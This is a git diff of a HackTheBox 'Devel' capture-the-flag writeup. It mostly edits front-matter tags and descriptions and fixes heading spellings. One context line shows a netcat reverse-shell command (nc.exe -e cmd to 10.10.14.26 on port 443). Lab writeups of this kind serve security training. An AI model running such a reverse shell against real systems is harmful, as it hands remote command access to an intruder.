@@ -1,7 +1,21 @@
-﻿---
+---
 description: >-
-  Devel HackTheBox Easy Windows machine writeup covering SMB enumeration and privilege escalation, with practical commands, foothold analysis, and privilege escalation notes.
+  Devel HackTheBox Easy Windows machine writeup covering aspnet_client, iisstart.htm,
+  welcome.png, with practical enumeration, exploitation, foothold, and privilege escalation
+  notes.
 icon: windows
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - windows
+  - easy
+  - devel
+  - aspnet-client
+  - iisstart-htm
+  - welcome-png
+  - penetration-testing
+  - privilege-escalation
 layout:
   width: default
   title:
@@ -17,14 +31,15 @@ layout:
   metadata:
     visible: true
   tags:
-    visible: true
+    visible: false
   actions:
     visible: true
 ---
+
 # Devel HackTheBox Writeup
 {% embed url="https://app.hackthebox.com/machines/Devel" %}
 
-## Recognition
+## Reconnaissance
 
 **Workspace Setup:**
 
@@ -170,7 +185,7 @@ C:/inetpub/wwwroot/nc.exe -e cmd 10.10.14.26 443
 
 ## **Privilege Escalation**
 
-### Kernel Explotation: <a href="#kernel-explotation" id="kernel-explotation"></a>
+### Kernel Exploitation <a href="#kernel-exploitation" id="kernel-exploitation"></a>
 
 #### **System Information Check**
 
